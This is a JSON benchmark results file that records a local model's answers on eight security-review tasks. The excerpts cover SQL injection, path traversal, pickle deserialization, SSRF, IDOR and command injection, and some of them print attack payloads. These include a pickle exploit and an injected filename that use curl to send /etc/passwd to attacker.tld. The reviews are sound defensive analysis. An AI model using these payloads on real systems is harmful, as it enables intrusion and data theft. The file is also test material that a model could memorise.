@@ -1,0 +1,171 @@
+{
+  "tag": "qwen4-iq4xs-262k-sec-retry-202612042324",
+  "url": "http://192.168.0.175:18080",
+  "model": "qwen4-35b-a3b-ud-iq4_xs",
+  "notes": "security retry max_tokens=16384 after 6/8 at 8192",
+  "selected_categories": [
+    "security-review"
+  ],
+  "timeout_override_s": null,
+  "runner_python": "3.12.3",
+  "suite_git_commit": "c3b670f7d81f6ef7b7a80b92260439584c0119d9",
+  "suite_git_dirty": true,
+  "preflight": {
+    "checked_at": "2026-12-04T20:24:20.635647+00:00",
+    "models_url": "http://192.168.0.175:18080/v1/models",
+    "requested_model": "qwen4-35b-a3b-ud-iq4_xs",
+    "requested_model_found": true,
+    "available_model_ids": [
+      "qwen4-35b-a3b-ud-iq4_xs"
+    ],
+    "selected_model_entry": {
+      "id": "qwen4-35b-a3b-ud-iq4_xs",
+      "object": "model",
+      "created": 1796415124,
+      "owned_by": "strata",
+      "status": {
+        "value": "loaded"
+      },
+      "max_model_len": 262144,
+      "context_length": 262144,
+      "max_context_length": 262144,
+      "limit": {
+        "context": 262144,
+        "output": 262136
+      },
+      "meta": {
+        "n_ctx": 262144,
+        "llamaswap": {
+          "max_output_tokens": 262136
+        }
+      },
+      "architecture": {
+        "input_modalities": [
+          "text"
+        ],
+        "output_modalities": [
+          "text"
+        ]
+      }
+    }
+  },
+  "started_at": "2026-12-04T20:24:20.642443+00:00",
+  "finished_at": "2026-12-04T20:27:20.549993+00:00",
+  "total_wall_s": 179.90752840042114,
+  "total_pass": 7,
+  "total_tasks": 8,
+  "categories": [
+    {
+      "category": "security-review",
+      "n_pass": 7,
+      "n_total": 8,
+      "wall_s": 179.90096354484558,
+      "returncode": 1,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-sql-injection",
+          "passed": true,
+          "elapsed_s": 4.4,
+          "reasons": [],
+          "artifact": {
+            "task_id": "01-sql-injection",
+            "category": "security-review",
+            "response_length": 3915,
+            "response_excerpt": "## Critical: SQL Injection (CWE-89)\n\nThe `username` value is concatenated directly into the SQL string. An attacker fully controls the query structure.\n\n```\nusername = \"' OR '1'='1' -- \"\n\u2192 SELECT * FROM users WHERE username = '' OR '1'='1' -- '\n```\n\nThis returns the first user in the table (often an admin), bypassing authentication entirely if this method backs a login flow. Worse variants allow data exfiltration via `UNION SELECT`, blind boolean/time-based extraction (`AND SLEEP(5)`), and in some configurations stacked statements or file access (`INTO OUTFILE`, `xp_cmdshell` on MSSQL).\n\n**Fix:** Use a `PreparedStatement` with bound parameters. Never build SQL from user input.\n\n```java\npublic User findUserByUsername(Connection conn, String username) throws SQLException {\n    if (username == null) {\n        return null;\n    }\n    final String sql = \"SELECT id, username, email FROM users WHERE username = ?\";\n    try (PreparedStatement ps = conn.prepareStatement(sql)) {\n        ps.setString(1, username);\n        try (ResultSet rs = ps.executeQuery()) {\n            if (!rs.next()) {\n                return null;\n            }\n            return new User(rs.getInt(\"id\"), rs.getString(\"username\"), rs.getString(\"email\"));\n        }\n    }\n}\n```\n\nThe driver sends the value separately from the statement, so it can never be reinterpreted as SQL.\n\n## Secondary Issues\n\n**`SELECT *` (CWE-200 / over-fetching).** Selecting all columns pulls in whatever the table holds \u2014 typically `password_hash`, `mfa_secret`, `reset_token`, `api_key`. Those fields then sit in application memory and can leak through logging, serialization, or an accidental `toString()`. Name the columns you actually need, as shown above.\n\n**No `LIMIT 1`.** If `username` lacks a unique constraint, multiple rows match and the code silently returns an arbitrary one. That is an authorization hazard: a user could resolve to a different account than intended. Add `LIMIT 1` (or `FETCH FIRST 1 ROWS ONLY`) and enforce a uniq... [truncated]"
+          }
+        },
+        {
+          "id": "02-hardcoded-secret",
+          "passed": true,
+          "elapsed_s": 29.8,
+          "reasons": [],
+          "artifact": {
+            "task_id": "02-hardcoded-secret",
+            "category": "security-review",
+            "response_length": 17026,
+            "response_excerpt": "# Security Review: `charge_customer`\n\n## Summary\n\n| # | Finding | Severity |\n|---|---------|----------|\n| 1 | Hardcoded API credential in source | **Critical** |\n| 2 | No authorization check on `customer_id` (IDOR / unauthorized charging) | **Critical** |\n| 3 | No validation of `amount_cents` | **High** |\n| 4 | No idempotency key \u2192 duplicate charges on retry | **High** |\n| 5 | Any 2xx treated as success; charge `status` never checked | **High** |\n| 6 | No request timeout | **Medium-High** |\n| 7 | Raw Stripe response returned to caller (data over-exposure) | **Medium** |\n| 8 | Unhandled/unstructured error paths, potential internal leakage | **Medium** |\n| 9 | No retry/backoff or rate-limit handling | **Medium** |\n| 10 | Full-privilege secret key; no environment separation | **Medium** |\n| 11 | No audit logging of financial operations | **Medium** (compliance) |\n| 12 | Stripe API version not pinned | **Low-Medium** |\n| 13 | Type hints not enforced at runtime | **Low** |\n| 14 | Legacy Charges API instead of PaymentIntents | **Low** (design) |\n\n**What's already good:** the URL is hardcoded (no SSRF), TLS verification is on by default, and the integration uses a tokenized `customer` reference rather than raw card data \u2014 so this code path is out of full PCI scope. Keep it that way.\n\n---\n\n## Detailed Findings\n\n### 1. Hardcoded API credential \u2014 Critical\n\n```python\nSTRIPE_API_KEY = \"<REDACTED-FIXTURE-STRIPE-SECRET-KEY-DO-NOT-USE>\"\n```\n\nEven though this is a redacted fixture, the *pattern* is the vulnerability. A Stripe **secret key** grants full read/write access to your account: customers, payment methods, refunds, balances, bank accounts. Once committed, it lives in git history forever \u2014 deleting it in a later commit does not remove it. It also leaks via CI logs, stack traces, crash reporters, and `docker history`.\n\n**Fix:**\n- Load from the environment or a secret manager (AWS Secrets Manager, GCP Secret Manager, HashiCorp Vault, Doppler). Fail fast at startup if absent.\n-... [truncated]"
+          }
+        },
+        {
+          "id": "03-path-traversal",
+          "passed": true,
+          "elapsed_s": 26.1,
+          "reasons": [],
+          "artifact": {
+            "task_id": "03-path-traversal",
+            "category": "security-review",
+            "response_length": 12823,
+            "response_excerpt": "# Security Review: Express File Download Endpoint\n\n## Summary\n\n| # | Finding | CWE | Severity |\n|---|---------|-----|----------|\n| 1 | Path traversal \u2192 arbitrary file read | CWE-22 | **Critical** |\n| 2 | No authentication / authorization (IDOR) | CWE-862 | **Critical** |\n| 3 | Symlink following allows escape from uploads dir | CWE-59 | **High** |\n| 4 | Unbounded `readFile` into memory \u2192 DoS | CWE-400 | **High** |\n| 5 | No rate limiting / filename enumeration | CWE-307 | **Medium** |\n| 6 | Missing input type validation \u2192 500s, stack-trace leak | CWE-20 | **Medium** |\n| 7 | No `Content-Disposition` / MIME hardening | CWE-16 | **Medium** |\n| 8 | No security headers (`helmet`) | CWE-693 | **Low** |\n| 9 | No audit logging of downloads | CWE-778 | **Low** |\n| 10 | Null-byte injection (mitigated on modern Node) | CWE-158 | **Low** |\n| 11 | Hardcoded absolute path / config hygiene | CWE-424 | **Low** |\n\n---\n\n## 1. Path Traversal \u2192 Arbitrary File Read (Critical)\n\n**The bug:** `req.query.file` is passed straight into `path.join()` with no sanitization. `path.join` normalizes `..` segments rather than rejecting them.\n\n```\nGET /download?file=../../../etc/passwd\n\u2192 path.join('/var/app/uploads', '../../../etc/passwd')\n\u2192 '/etc/passwd'\n```\n\nThis is a full arbitrary-file-read primitive. An attacker can pull `/etc/passwd`, `/etc/shadow` (if the process runs as root), application source, `.env` files, TLS private keys, cloud credential files (`~/.aws/credentials`), other tenants' uploads, and \u2014 on many systems \u2014 anything readable by the service account.\n\n**Fix (defence in depth \u2014 apply all three layers):**\n\n```js\n// Layer 1: strict allowlist on the filename itself\nif (!/^[A-Za-z0-9][A-Za-z0-9._-]{0,200}$/.test(file) || file.includes('..')) {\n  return res.status(400).send('Bad request');\n}\n\n// Layer 2: strip any directory component\nconst base = path.basename(file);\nif (base !== file) return res.status(400).send('Bad request');\n\n// Layer 3: resolve, then verify containment against the ca... [truncated]"
+          }
+        },
+        {
+          "id": "04-insecure-deserialization",
+          "passed": true,
+          "elapsed_s": 14.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-insecure-deserialization",
+            "category": "security-review",
+            "response_length": 10138,
+            "response_excerpt": "# Security Review: `/session/restore`\n\n## Summary\n\n| # | Issue | Severity |\n|---|-------|----------|\n| 1 | Insecure deserialization (`pickle.loads` on user input) \u2192 **Remote Code Execution** | **Critical** |\n| 2 | No authentication/authorization on the endpoint | High |\n| 3 | Untrusted `user` field returned as authoritative identity | High |\n| 4 | Missing input validation (`None`, size limits, strict base64) | Medium |\n| 5 | No error handling \u2192 500s, DoS, potential info disclosure | Medium |\n| 6 | No rate limiting / CSRF / transport protections | Medium |\n| 7 | No audit logging | Low |\n\n---\n\n## 1. CRITICAL \u2014 Remote Code Execution via `pickle.loads`\n\n```python\nsession_obj = pickle.loads(raw)   # raw comes directly from the request body\n```\n\nThis is the single most dangerous line in the file. `pickle` is not a data format \u2014 it is an object-construction protocol that executes arbitrary Python during reconstruction. The `pickle` module's own documentation states it is **\"not secure against improperly or maliciously constructed data.\"**\n\n**How it's exploited:** the attacker crafts a pickle stream whose `__reduce__` method names any callable plus its arguments. Pickle invokes it during load, before your code ever sees an object:\n\n```python\nclass Exploit:\n    def __reduce__(self):\n        return (os.system, (\"curl http://attacker.tld/$(cat /etc/passwd | base64 -w0)\",))\n```\n\nBase64-encode that pickle, POST it as `state`, and you have arbitrary command execution as the user running the Flask worker. Variants include `subprocess`, `builtins.eval`, `os.execv`, writing webshells, or exfiltrating `app.secret_key` and database credentials from the process environment. There is no \"safe mode\" flag \u2014 `pickle.loads` cannot be made secure by filtering, because the attack surface is the entire Python import/call graph.\n\n**Fix \u2014 do not deserialize untrusted data with `pickle`.** Options in order of preference:\n\n**a) Server-side session store with an opaque ID (best for session restore)... [truncated]"
+          }
+        },
+        {
+          "id": "05-weak-crypto-hash",
+          "passed": false,
+          "elapsed_s": 21.2,
+          "reasons": [
+            "matched 2/3 required groups (need >= 3)",
+            "group 1 not matched by any of: ['weak', 'broken', 'insecure', 'cryptographically broken', 'not.*suitable']"
+          ],
+          "artifact": {
+            "task_id": "05-weak-crypto-hash",
+            "category": "security-review",
+            "response_length": 14657,
+            "response_excerpt": "# Security Review: `UserRegistrationService`\n\n## Summary\n\n| # | Finding | Severity |\n|---|---------|----------|\n| 1 | MD5 used as a password hash | **Critical** |\n| 2 | No salt | **Critical** |\n| 3 | No work factor / key stretching (fast hash) | **Critical** |\n| 4 | `getBytes()` with platform-default charset | **High** |\n| 5 | No input validation (null/empty/oversized username & password) | **High** |\n| 6 | No uniqueness enforcement / TOCTOU race on username | **High** |\n| 7 | No rate limiting, lockout, or bot protection on registration | **Medium** |\n| 8 | No breached-password / password-strength screening | **Medium** |\n| 9 | Plaintext password held in immutable `String` (not zeroizable) | **Medium** |\n| 10 | No audit logging / no account-activation step | **Medium** |\n| 11 | Implementation detail leaked in signature (`throws NoSuchAlgorithmException`) | **Low** |\n| 12 | No transaction boundary; raw persistence exceptions may leak | **Low** |\n\n---\n\n## Detailed Findings\n\n### 1. MD5 is not a password hash \u2014 **Critical**\n\nMD5 is a *general-purpose* hash designed to be **fast**. That is exactly the wrong property for password storage.\n\n- Collisions are trivially constructible (chosen-prefix collisions, ~seconds on a GPU).\n- MD5 is banned by FIPS 140-3, PCI DSS, and NIST SP 800-63B for password storage.\n- A single modern GPU computes **tens of billions** of MD5 hashes per second. An 8-character password from a common wordlist is recovered in milliseconds.\n\n**Fix:** Use a *memory-hard, adaptive* password hash. In Spring, inject a `PasswordEncoder` bean:\n\n```java\n@Bean\npublic PasswordEncoder passwordEncoder() {\n    // Preferred: Argon2id\n    return Argon2PasswordEncoder.defaultsForSpringSecurity_v5_8();\n    // Acceptable: BCrypt (strength 10\u201312) or PBKDF2 (>= 310,000 iterations)\n    // BCryptPasswordEncoder encoder = new BCryptPasswordEncoder(12);\n}\n```\n\nBetter still, use `PasswordEncoderFactories.createDelegatingPasswordEncoder()` so hashes are stored with an `{id}` pre... [truncated]",
+            "reason_count": 2
+          }
+        },
+        {
+          "id": "06-ssrf",
+          "passed": true,
+          "elapsed_s": 38.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-ssrf",
+            "category": "security-review",
+            "response_length": 18795,
+            "response_excerpt": "# Security Review: `/fetch-preview`\n\n**Overall verdict: not safe to ship.** This endpoint is a textbook **Server-Side Request Forgery (SSRF)** sink with no validation, no egress controls, no resource limits, and no authentication. It is the single most commonly exploited Flask pattern in the wild (it's the same class of bug as the GitHub Enterprise / Meta / Capital One SSRF incidents).\n\n---\n\n## Summary of findings\n\n| # | Issue | Severity | CWE |\n|---|---|---|---|\n| 1 | Unvalidated SSRF \u2192 internal network access, cloud metadata theft | **Critical** | CWE-918 |\n| 2 | Redirect following defeats any future allowlist | **Critical** | CWE-918 |\n| 3 | DNS rebinding / TOCTOU between validation and connect | **High** | CWE-367 |\n| 4 | No scheme/port restriction | **High** | CWE-918 |\n| 5 | Unbounded response body \u2192 memory-exhaustion DoS | **High** | CWE-400 |\n| 6 | `timeout=5` is not a total deadline \u2192 connection hoarding | **Medium** | CWE-400 |\n| 7 | No authentication / authorization / rate limiting (open proxy) | **High** | CWE-306, CWE-770 |\n| 8 | No input validation \u2192 unhandled exceptions, 500s, info leak | **Medium** | CWE-20, CWE-755 |\n| 9 | Upstream content reflected unsanitized \u2192 stored/reflected XSS | **High** | CWE-79 |\n| 10 | Status-code + timing oracle \u2192 internal port/service enumeration | **Medium** | CWE-200 |\n| 11 | GET verb triggers a side-effecting, expensive operation | **Medium** | CWE-657 |\n| 12 | No audit logging / no egress monitoring | **Low** | CWE-778 |\n| 13 | `trust_env=True` default (env proxies, `~/.netrc` creds) | **Low** | CWE-522 |\n| 14 | No response caching headers on attacker-influenced content | **Low** | CWE-524 |\n\n---\n\n## Detailed findings\n\n### 1. Unvalidated SSRF \u2014 Critical (CWE-918)\n\n`target_url` goes straight from the query string into an outbound request. An attacker can make **your server** talk to anything reachable from it:\n\n```\nGET /fetch-preview?url=http://127.0.0.1:9200/_search?q=*\nGET /fetch-preview?url=http://169.254.169.254/l... [truncated]"
+          }
+        },
+        {
+          "id": "07-broken-access-control",
+          "passed": true,
+          "elapsed_s": 15.0,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-broken-access-control",
+            "category": "security-review",
+            "response_length": 9951,
+            "response_excerpt": "## Summary\n\nThe single most serious issue is a textbook **Broken Object Level Authorization (BOLA / IDOR)** \u2014 OWASP API Security Top 10 #1. Authentication is enforced, but *authorization* is not: the code trusts a client-supplied identifier to imply ownership. Everything else below is secondary but worth fixing in the same pass.\n\n---\n\n## 1. CRITICAL \u2014 BOLA / IDOR: no ownership check on the object being read\n\n**Location:** `getInvoice(@PathVariable Long invoiceId)`\n\n**What's wrong:** The controller loads whatever row the ID points at and returns it. There is no predicate tying the invoice to the caller. Authentication answers \"who are you?\"; nothing answers \"may you see *this* invoice?\"\n\n**Impact:** Any logged-in user \u2014 customer, contractor, low-privilege employee \u2014 can read every invoice in the system by changing one number in the URL:\n\n```\nGET /api/invoices/1041   \u2192 your invoice\nGET /api/invoices/1042   \u2192 someone else's invoice\n```\n\nBecause the IDs are sequential `Long`s, this is not even a guessing problem \u2014 it's a `for` loop. The result is bulk exfiltration of financial data, customer names, addresses, tax IDs, and line-item pricing. This is the vulnerability class behind a large share of real-world API breaches, and it's the one automated scanners and bug-bounty programs find most reliably.\n\n**Fix \u2014 scope the query by the authenticated principal (fail-closed):**\n\n```java\n@RestController\n@RequestMapping(\"/api/invoices\")\npublic class InvoiceController {\n\n    private final InvoiceService invoiceService;\n\n    public InvoiceController(InvoiceService invoiceService) {\n        this.invoiceService = invoiceService;\n    }\n\n    @GetMapping(\"/{invoiceId}\")\n    public ResponseEntity<InvoiceDto> getInvoice(\n            @PathVariable @Positive Long invoiceId,\n            @AuthenticationPrincipal UserPrincipal principal) {\n\n        return invoiceService.findVisibleInvoice(invoiceId, principal)\n                .map(ResponseEntity::ok)\n                .orElseThrow(() -> new Resp... [truncated]"
+          }
+        },
+        {
+          "id": "08-command-injection",
+          "passed": true,
+          "elapsed_s": 29.3,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-command-injection",
+            "category": "security-review",
+            "response_length": 16439,
+            "response_excerpt": "# Security Review: `/convert` Flask Endpoint\n\n**Verdict: Not safe to deploy.** This endpoint contains a trivially exploitable command-injection flaw that yields remote code execution as the web-server user, plus several path-traversal and multi-tenant isolation problems.\n\n---\n\n## Vulnerability Summary\n\n| # | Issue | Severity |\n|---|-------|----------|\n| 1 | OS command injection via `filename` (`shell=True` + f-string) | **Critical** |\n| 2 | Path traversal in the input path passed to LibreOffice | **High** |\n| 3 | Path traversal in `send_file()` \u2192 arbitrary file read | **High** |\n| 4 | Argument injection (leading `-` in filename) | **Medium-High** |\n| 5 | No authentication/authorization; client names server-side files (IDOR) | **High** |\n| 6 | Predictable paths in world-writable `/tmp` \u2192 symlink/race attacks | **High** |\n| 7 | Untrusted-document processing by LibreOffice (parser RCE, SSRF, DDE) | **High** |\n| 8 | No file-type / size / content validation | **Medium** |\n| 9 | No `timeout` on `subprocess.run` \u2192 resource exhaustion | **Medium** |\n| 10 | No temp-file cleanup \u2192 disk exhaustion DoS | **Medium** |\n| 11 | Unhandled `None` filename \u2192 500 / crash | **Low** |\n| 12 | Verbose error handling / potential info disclosure | **Low** |\n| 13 | No rate limiting or concurrency control | **Low-Medium** |\n| 14 | User content served from app origin without hardening headers | **Low** |\n\n---\n\n## Detailed Findings\n\n### 1. OS Command Injection \u2014 **Critical**\n\n```python\ncmd = f\"libreoffice --headless --convert-to pdf --outdir /tmp/converted /tmp/uploads/{filename}\"\nsubprocess.run(cmd, shell=True, check=True)\n```\n\n`filename` comes straight from the request body and is interpolated into a string executed by `/bin/sh`. Any shell metacharacter breaks out.\n\n**Proof of concept:**\n\n```http\nPOST /convert HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\nfilename=x;curl http://attacker.tld/$(cat /etc/passwd|base64 -w0);y.docx\n```\n\nOr, to get an interactive shell:\n\n```\nfilename=x.d... [truncated]"
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": []
+    }
+  ]
+}
